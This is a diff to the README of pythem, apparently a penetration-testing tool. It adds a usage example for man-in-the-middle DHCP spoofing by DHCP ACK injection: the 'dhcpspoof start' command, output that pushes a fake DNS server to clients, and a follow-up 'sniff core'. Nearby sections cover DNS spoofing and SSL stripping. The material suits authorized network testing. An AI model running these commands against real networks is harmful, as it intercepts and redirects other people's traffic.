@@ -35,6 +35,21 @@
   [+] DNS spoofing initialized.
   pythem> sniff core
 ```
+
+##Man-in-the-middle DHCP spoofing - DHCP ACK Injection
+
+```
+  pythem> dhcpspoof start
+  [+] DHCP Server IP address: 192.168.1.1
+  [+] Broadcast address: 192.168.1.255
+  [+] Subnet mask: 255.255.255.0
+  [+] Router IP address: 192.168.1.1
+  [+] Domain: home
+  [+] DNS Server IP address: 192.168.1.4 (fake)
+  [+] DHCP spoofing initialized.
+  pythem> sniff core
+```
+
 ##Man-in-the-middle HSTS bypass - Strip SSL
 
 ```
